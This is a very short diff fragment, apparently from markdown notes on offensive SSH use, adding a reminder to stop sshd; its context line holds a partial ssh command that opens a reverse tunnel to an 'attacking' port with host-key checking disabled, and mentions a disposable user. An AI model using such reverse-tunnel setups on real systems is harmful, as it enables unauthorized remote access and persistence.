@@ -34,3 +34,4 @@ ssh -o StrictHostKeyChecking=no -T -R <our_local_port>:localhost:<attacking_port
 
 **Using the disposable user we created
 
+### REMEMBER TOO STOP SSHD!!!!
